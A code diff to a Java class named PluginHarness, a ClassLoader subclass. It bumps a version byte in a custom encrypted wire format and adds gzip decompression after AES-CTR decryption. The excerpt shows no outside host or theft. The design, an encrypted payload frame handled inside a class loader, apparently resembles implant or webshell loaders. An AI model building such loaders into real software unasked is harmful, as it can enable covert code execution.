@@ -39,7 +39,7 @@ public final class PluginHarness extends ClassLoader {
 
     private static byte[] pack(byte[] enc, byte[] mac, byte[] endpoint, byte[] magic, byte[] plain) throws Exception {
         byte[] wire = new byte[64 + plain.length];
-        wire[0] = magic[0]; wire[1] = magic[1]; wire[2] = 0x30; wire[3] = 0; wire[4] = 0x02;
+        wire[0] = magic[0]; wire[1] = magic[1]; wire[2] = 0x40; wire[3] = 0; wire[4] = 0x02;
         wire[5] = (byte) (plain.length >>> 16); wire[6] = (byte) (plain.length >>> 8); wire[7] = (byte) plain.length;
         System.arraycopy(endpoint, 0, wire, 8, 16);
         long now = System.currentTimeMillis() / 1000L;
@@ -64,7 +64,17 @@ public final class PluginHarness extends ClassLoader {
     private static byte[] decrypt(byte[] enc, byte[] wire) throws Exception {
         byte[] nonce = new byte[12]; System.arraycopy(wire, 24, nonce, 0, 12);
         byte[] encrypted = new byte[wire.length - 64]; System.arraycopy(wire, 48, encrypted, 0, encrypted.length);
-        return aesCtr(enc, nonce, encrypted);
+        byte[] plain = aesCtr(enc, nonce, encrypted);
+        if ((wire[3] & 8) != 0 && plain.length > 0) {
+            java.util.zip.GZIPInputStream gis = new java.util.zip.GZIPInputStream(new java.io.ByteArrayInputStream(plain));
+            ByteArrayOutputStream bos = new ByteArrayOutputStream();
+            byte[] buf = new byte[4096];
+            int n;
+            while ((n = gis.read(buf)) != -1) bos.write(buf, 0, n);
+            gis.close();
+            plain = bos.toByteArray();
+        }
+        return plain;
     }
 
     public static void main(String[] args) throws Exception {
